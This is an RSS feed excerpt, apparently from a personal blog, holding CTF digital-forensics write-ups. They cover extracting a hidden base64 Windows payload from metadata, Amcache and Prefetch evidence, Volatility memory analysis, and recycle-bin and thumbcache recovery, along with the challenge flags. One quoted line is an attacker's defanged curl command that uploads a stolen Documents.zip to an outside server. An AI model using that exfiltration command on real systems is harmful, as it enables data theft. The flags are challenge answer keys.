+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;match&lt;/span&gt; &lt;span class="o"&gt;=&lt;/span&gt; &lt;span class="n"&gt;re&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;search&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="sa"&gt;r&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;&amp;lt;dc:description&amp;gt;(.*?)&amp;lt;/dc:description&amp;gt;&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="n"&gt;content&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="n"&gt;re&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;DOTALL&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="n"&gt;decoded&lt;/span&gt; &lt;span class="o"&gt;=&lt;/span&gt; &lt;span class="n"&gt;base64&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;b64decode&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="k"&gt;match&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;group&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="mi"&gt;1&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;strip&lt;/span&gt;&lt;span class="p"&gt;())&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;print&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;decoded&lt;/span&gt;&lt;span class="p"&gt;[:&lt;/span&gt;&lt;span class="mi"&gt;2&lt;/span&gt;&lt;span class="p"&gt;],&lt;/span&gt; &lt;span class="nb"&gt;len&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;decoded&lt;/span&gt;&lt;span class="p"&gt;))&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;with&lt;/span&gt; &lt;span class="nb"&gt;open&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="s1"&gt;&amp;#39;payload.exe&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt; &lt;span class="s1"&gt;&amp;#39;wb&amp;#39;&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt; &lt;span class="k"&gt;as&lt;/span&gt; &lt;span class="n"&gt;f&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="n"&gt;f&lt;/span&gt;&lt;span class="o"&gt;.&lt;/span&gt;&lt;span class="n"&gt;write&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;decoded&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The result was 14,848 bytes and started with &lt;code&gt;MZ&lt;/code&gt;, which means it is a Windows program.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{description}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q2. What is the SHA256 of the malware?&lt;/strong&gt;&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-powershell" data-lang="powershell"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;Get-FileHash&lt;/span&gt; &lt;span class="n"&gt;-Algorithm&lt;/span&gt; &lt;span class="n"&gt;SHA256&lt;/span&gt; &lt;span class="p"&gt;.\&lt;/span&gt;&lt;span class="n"&gt;payload&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="py"&gt;exe&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;nexsec25{ca9e35196f04dca67275784a8bd05b9c4e7058721204ccd5eef38244b954e1c3}&lt;/code&gt;&lt;/p&gt;
+&lt;h2 id="heres-the-dump-q1"&gt;&lt;a href="#heres-the-dump-q1" class="header-anchor"&gt;&lt;/a&gt;Here&amp;rsquo;s the dump, Q1
+&lt;/h2&gt;&lt;p&gt;A user downloaded a suspicious file, and it was deleted afterwards. We had to find its SHA1
+hash without having the file.&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;Prefetch&lt;/strong&gt; had an entry named &lt;code&gt;A.EXE-04BF3E92.pf&lt;/code&gt;, so a program called &lt;code&gt;A.exe&lt;/code&gt; had run.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;The MFT&lt;/strong&gt; had no record of it, which fits with the file being deleted.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Windows Defender logs&lt;/strong&gt; and the &lt;strong&gt;BITS database&lt;/strong&gt; had nothing useful.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Amcache&lt;/strong&gt; had the answer. Windows keeps details there about programs that have run, even
+after the file is gone.&lt;/li&gt;
+&lt;/ol&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;span class="lnt"&gt;4
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;FileId : 0000a86dfbc01e9f834ed18b3e7bfc183d1381a5aac4
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;LowerCaseLongPath : c:\users\alina\downloads\a.exe
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;Size : 1953450 bytes
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;BinaryType : pe32_i386
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The &lt;code&gt;FileId&lt;/code&gt; is four zeros followed by the SHA1 hash, so I removed the zeros.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{A86DFBC01E9F834ED18B3E7BFC183D1381A5AAC4}&lt;/code&gt;&lt;/p&gt;
+&lt;h2 id="memoir-q9"&gt;&lt;a href="#memoir-q9" class="header-anchor"&gt;&lt;/a&gt;MEMOIR, Q9
+&lt;/h2&gt;&lt;p&gt;&lt;strong&gt;What was the name of the archive the attacker stole?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Earlier questions had already identified the backdoor, &lt;code&gt;team.exe&lt;/code&gt;, as process 3368. I dumped
+its memory with Volatility 3:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;python vol.py -f memdump.mem windows.memmap --pid &lt;span class="m"&gt;3368&lt;/span&gt; --dump
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Then I searched the dump for the PowerShell command that makes ZIP files:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-powershell" data-lang="powershell"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;Select-String&lt;/span&gt; &lt;span class="n"&gt;-Path&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;pid.3368.dmp&amp;#34;&lt;/span&gt; &lt;span class="n"&gt;-Pattern&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;Compress-Archive&amp;#34;&lt;/span&gt; &lt;span class="n"&gt;-Context&lt;/span&gt; &lt;span class="mf"&gt;3&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="mf"&gt;3&lt;/span&gt; &lt;span class="p"&gt;|&lt;/span&gt; &lt;span class="nb"&gt;Select-Object&lt;/span&gt; &lt;span class="n"&gt;-First&lt;/span&gt; &lt;span class="mf"&gt;5&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;Compress-Archive -Path C:\Users\azman\Documents -DestinationPath C:\Users\azman\AppData\Local\Temp\Documents.zip
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;To check that it really left the machine, I searched for upload commands too, and found one
+sending the file to the attacker&amp;rsquo;s server (address changed so it can&amp;rsquo;t be clicked):&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -F &amp;#34;file=@C:\Users\azman\AppData\Local\Temp\Documents.zip&amp;#34; hxxp://188.166.181[.]254/upload
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;NEXSEC25{Documents.zip}&lt;/code&gt;&lt;/p&gt;
+&lt;h2 id="takeaways"&gt;&lt;a href="#takeaways" class="header-anchor"&gt;&lt;/a&gt;Takeaways
+&lt;/h2&gt;&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;Deleted does not mean gone.&lt;/strong&gt; Amcache, Prefetch and the Recycle Bin each kept evidence of
+files that had been removed.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Put failures and successes on one timeline.&lt;/strong&gt; That is where you see the moment a brute
+force works.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Look for what is the wrong size.&lt;/strong&gt; A 20 KB metadata file gave away the hidden malware.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;You don&amp;rsquo;t always need to decompile.&lt;/strong&gt; Function names and constants were enough to
+understand the ransomware and get the document back.&lt;/li&gt;
+&lt;/ul&gt;</description></item><item><title>Siber Siaga 2025: Preliminary</title><link>https://rizzykun.github.io/p/siber-siaga-2025-preliminary/</link><pubDate>Mon, 22 Sep 2025 11:45:47 +0000</pubDate><guid>https://rizzykun.github.io/p/siber-siaga-2025-preliminary/</guid><description>&lt;img src="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-01.png" alt="Featured image of post Siber Siaga 2025: Preliminary" /&gt;&lt;h1 id="challenge-5--dumpster-diving"&gt;&lt;a href="#challenge-5--dumpster-diving" class="header-anchor"&gt;&lt;/a&gt;Challenge 5 : Dumpster Diving
+&lt;/h1&gt;&lt;p&gt;Solved by: Rizzykun&lt;/p&gt;
+&lt;p&gt;Description:&lt;/p&gt;
+&lt;p&gt;Aiya. I accidentally deleted the flag when cleaning up my Desktop.&lt;/p&gt;
+&lt;p&gt;Flag Format: SIBER25{flag} Zip Password: 0b20ca0c4860364140f51583e32bb28cdeecf13ebad62fd66b4f9786bf2c700d Challenge Creator: @identities&lt;/p&gt;
+&lt;p&gt;Answer : &lt;/p&gt;
+&lt;p&gt;Given an image file and .txt file. I immediately opened the image file using Exterro FTK Imager.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-01.png"
+width="1600"
+height="900"
+srcset="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-01_hu_947b19660d4cc438.png 480w, https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-01_hu_452933cd8cd9b8ad.png 1024w, https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-01.png 1600w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Screenshot 1"
+class="gallery-image"
+data-flex-grow="177"
+data-flex-basis="426px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;As I was traversing through the image file, I found multiple image files in the recycle bin. When I click it to read as ASCII, I get the flag : &lt;/p&gt;
+&lt;p&gt;Flag = SIBER25{1OokiN6_foR_7R4ShED_1T3ms}&lt;/p&gt;
+&lt;h1 id="challenge-6--viewport"&gt;&lt;a href="#challenge-6--viewport" class="header-anchor"&gt;&lt;/a&gt;Challenge 6 : Viewport
+&lt;/h1&gt;&lt;p&gt;Solved by: Rizzykun&lt;/p&gt;
+&lt;p&gt;Description:&lt;/p&gt;
+&lt;p&gt;Oops. I accidentally deleted the flag when cleaning up my Desktop.&lt;/p&gt;
+&lt;p&gt;Flag Format: SIBER25{flag} Zip Password: e0ff450ab4c79a7810ad46b45f4b8f10678a63df866757566d17b8b998be4161 Challenge Creator: @identities&lt;/p&gt;
+&lt;p&gt;Answer : &lt;/p&gt;
+&lt;p&gt;Just like the Dumpster challenge, I quickly open the image file given using  Exterro FTK Imager. &lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-02.png"
+width="401"
+height="397"
+srcset="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-02.png 401w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Screenshot 2"
+class="gallery-image"
+data-flex-grow="101"
+data-flex-basis="242px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;I found out there were multiple interesting file directories, and when for looking.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-03.png"
+width="593"
+height="255"
+srcset="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-03_hu_b115c1e8898552e6.png 480w, https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-03.png 593w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Screenshot 3"
+class="gallery-image"
+data-flex-grow="232"
+data-flex-basis="558px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;In the explorer folder, I noticed there are multiple deleted files. So I try to export them to my laptop and try to see it using tools named Thumb cache viewer.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-04.png"
+width="1600"
+height="904"
+srcset="https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-04_hu_bf46b60d7df28302.png 480w, https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-04_hu_16030c4d15ce6d52.png 1024w, https://rizzykun.github.io/p/siber-siaga-2025-preliminary/img-04.png 1600w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Screenshot 4"
+class="gallery-image"
+data-flex-grow="176"
+data-flex-basis="424px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;I check every single file and I see the flag in an image. Then I merged all the info from all the images and got the flag.&lt;/p&gt;
+&lt;p&gt;Flag = SIBER25{V3RY_sMA1L_thUm8n411S}&lt;/p&gt;</description></item></channel></rss>
